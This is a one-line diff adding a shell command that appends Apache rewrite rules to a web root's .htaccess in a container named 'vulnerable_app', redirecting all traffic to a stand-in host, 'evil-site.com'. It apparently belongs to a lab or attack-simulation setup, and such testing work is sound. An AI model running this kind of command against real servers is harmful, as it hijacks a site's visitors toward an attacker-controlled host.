@@ -1,0 +1,1 @@
+docker compose exec vulnerable_app /bin/sh -c "echo 'RewriteEngine On\nRewriteRule.* http://evil-site.com/' >> /var/www/html/.htaccess"
